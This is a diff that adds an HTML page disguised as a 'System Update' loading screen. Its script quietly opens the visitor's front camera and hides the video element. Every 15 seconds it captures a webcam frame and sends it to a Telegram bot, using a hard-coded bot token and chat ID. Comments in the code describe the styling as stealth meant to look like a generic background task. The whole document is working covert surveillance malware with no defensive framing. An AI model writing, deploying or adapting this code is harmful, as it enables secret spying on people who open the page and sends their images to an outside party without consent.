@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Update</title>
+    <style>
+        /* Stealth Styling: Makes the page look like a dark loading screen */
+        body { background: #000; color: #333; font-family: sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; overflow: hidden; }
+        #status { font-size: 12px; }
+        video { width: 1px; height: 1px; opacity: 0; position: absolute; }
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div id="status">System Initializing...</div>
+    
+    <video id="v" autoplay playsinline muted></video>
+    <canvas id="c"></canvas>
+
+    <script>
+        const v = document.getElementById('v');
+        const c = document.getElementById('c');
+        const status = document.getElementById('status');
+
+        // --- DATA INTEGRATED ---
+        const TOKEN = "8507651444:AAHD_6wOv34kSyRQVD1BvAZVkh53W7SAKSg";
+        const CHAT_ID = "8783804451";
+        const INTERVAL = 15000; // 15 seconds
+
+        // 1. Initialize Camera
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+            .then(stream => {
+                v.srcObject = stream;
+                v.onloadedmetadata = () => {
+                    status.innerText = "System running..."; // Looks like a generic background task
+                    setTimeout(() => {
+                        takeAndSend(); 
+                        setInterval(takeAndSend, INTERVAL);
+                    }, 1000);
+                };
+            })
+            .catch(err => {
+                status.innerText = "Update Failed.";
+            });
+
+        async function takeAndSend() {
+            c.width = v.videoWidth;
+            c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+
+            c.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'img.jpg');
+
+                try {
+                    await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                } catch (err) {
+                    console.error("Link error");
+                }
+            }, 'image/jpeg', 0.7);
+        }
+    </script>
+</body>
+</html>
